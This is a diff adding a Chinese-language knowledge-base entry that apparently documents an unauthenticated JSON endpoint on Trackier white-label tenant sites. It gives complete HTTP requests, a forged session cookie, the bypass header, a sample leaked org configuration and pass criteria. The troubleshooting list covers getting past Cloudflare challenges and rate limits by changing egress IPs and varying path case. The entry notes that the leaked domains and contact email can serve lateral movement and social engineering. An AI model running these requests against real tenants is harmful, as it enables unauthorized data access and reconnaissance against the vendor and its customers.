@@ -1,0 +1,104 @@
+# Trackier 白标租户 JSON 数据面未鉴权：/publisher/sendVerificationCodeToEmail.json 回显完整 org 配置
+
+## 适用对象
+Trackier 白标租户平台：`https://app.<tenant>.trackier.io`（PHP + SwiftMVC）。
+页面型路由加 `.json` 后缀、并带 `X-JSON-API: SwiftMVC` 时，服务端走 JSON 分支，跳过页面级登录守卫。
+
+## 前置条件
+- **无需有效账号/密码**：任意伪造或过期 `PHPSESSID` 即可（实测 `PHPSESSID=deadbeefdeadbeefdeadbeef00`）。
+- **必须带 `X-JSON-API: SwiftMVC`**：缺了会 302 到无扩展名路由。
+- 建议同时带 `X-Requested-With: XMLHttpRequest`、`Accept: application/json`，浏览器 UA。
+- 单线程 ≥1s/请求；先做一次正常访问做阴性基线。
+
+## 步骤 1：基线（确认该头是分支开关）
+
+```http
+GET /publisher/sendVerificationCodeToEmail HTTP/1.1
+Host: app.<tenant>.trackier.io
+Cookie: PHPSESSID=deadbeefdeadbeefdeadbeef00
+```
+
+→ `302 Found`，`Location: /publisher/sendVerificationCodeToEmail`
+
+## 步骤 2：打 JSON 分支
+
+```http
+GET /publisher/sendVerificationCodeToEmail.json HTTP/1.1
+Host: app.<tenant>.trackier.io
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/131.0.0.0 Safari/537.36
+Cookie: PHPSESSID=deadbeefdeadbeefdeadbeef00
+X-JSON-API: SwiftMVC
+X-Requested-With: XMLHttpRequest
+Accept: application/json, text/javascript, */*; q=0.01
+```
+
+响应（200，`application/json`，约 5.9KB）：
+
+```json
+{
+  "start": "2026-10-30",
+  "end": "2026-11-06",
+  "message": "Token Expired! Please try again",
+  "success": false,
+  "__token": "<NEW_TOKEN>",
+  "org": {
+    "name": "<TENANT_NAME>",
+    "domain": "app",
+    "pdomains": ["adwords.<tenant>.gotrackier.com"],
+    "tdomains": ["t.<vendor1>.com", "t.<vendor2>.xyz", "app.gotrackier.com",
+                 "clk.trackier.com", "<sub>.trackier.xyz", "<sub>.unilink.me"],
+    "plan": "free_trial",
+    "persona": "adagency",
+    "appearance": { "email": "<vendor-contact>@trackier.com" },
+    "billing": { "aff": { "ptypes": ["wire", "paypal", "paytm"] }, "adv": { "paypal": "" } },
+    "region": { "currency": "INR", "zone": "Asia/Kolkata", "lang": "en" },
+    "current_sub_id": "<objectid>",
+    "features": { "conv_csv_upload": 1, "conv_api_import": 1, "api_access": 1, "...": "..." }
+  }
+}
+```
+
+## 步骤 3：JSON 数据面旁证
+
+同一伪造会话 + 同头，请求任一已知公开 `.json` 端点：
+
+```http
+GET /insight/city.json?q=London&state= HTTP/1.1
+Host: app.<tenant>.trackier.io
+Cookie: PHPSESSID=deadbeefdeadbeefdeadbeef00
+X-JSON-API: SwiftMVC
+X-Requested-With: XMLHttpRequest
+```
+
+→ `200 application/json`，返回业务数据（城市/地区列表等）。
+说明 `.json` 数据面并未被审核中间件按后缀统一拦截，审核是按具体业务路由生效。
+
+## 判据
+
+| 判定项 | 期望现象 |
+|---|---|
+| 端点无需有效会话 | 伪造/过期 PHPSESSID 仍返回 200 JSON |
+| `X-JSON-API` 是内容协商开关 | 带上 → 200 JSON；去掉 → 302 到无扩展名路径 |
+| org 配置回显 | 响应体含 `org` 对象，关键字段见下 |
+| 即使 `success:false` 也算成立 | `message="Token Expired! Please try again"` 时 org 仍完整返回 |
+
+关键泄露字段：
+- `org.tdomains` / `org.pdomains` —— 内部与第三方追踪域名清单（可直接用于后续资产测绘/横向）
+- `org.plan` / `org.persona` —— 套餐与业务角色
+- `org.appearance.email` —— 供应商/运维联系邮箱（社会工程面）
+- `org.billing.aff.ptypes` —— 计费支付方式
+- `org.features.*` / `org.current_sub_id` —— 功能开关与订阅 ID
+
+## 失败时的常见原因
+1. **302 到无扩展名路径** —— 缺 `X-JSON-API: SwiftMVC`。
+2. **200 但正文是 HTML** —— 走了页面分支，补 `X-Requested-With: XMLHttpRequest` 与 `Accept: application/json`。
+3. **用了真实有效会话反而拿不到** —— 有效会话可能被登录后中间件/人工审核接管；伪造或过期 session 反而更干净（本漏洞的关键技巧）。
+4. **`success:false` 就判失败** —— 错；org 字段与 success/message 无关，照样回显。
+5. **403 / 429 / Cloudflare challenge** —— 租户前置 CDN；降速、换出口、路径大小写变体重试。
+6. **org 为空或字段被裁** —— 该租户已收紧（配置裁剪），只记录路由可达，不要外推。
+
+## 影响与边界
+- 泄露：租户名、套餐/计费方式、供应商/运维联系邮箱、内部与第三方追踪域名清单、功能开关、订阅 ID。
+- 不泄露：品牌方的终端用户 PII（手机号/邮箱）；不要把它写成用户数据泄露。
+- 同端点另有「OTP 邮件无频控/无存在性校验」的邮件轰炸问题，见知识库条目
+  `trackier-publisher-send-verification-code-no-ratelimit-mailb`；两者根因相邻（该 JSON 路由未鉴权），但利用点与影响不同，本条目只记录 **org 配置回显**。
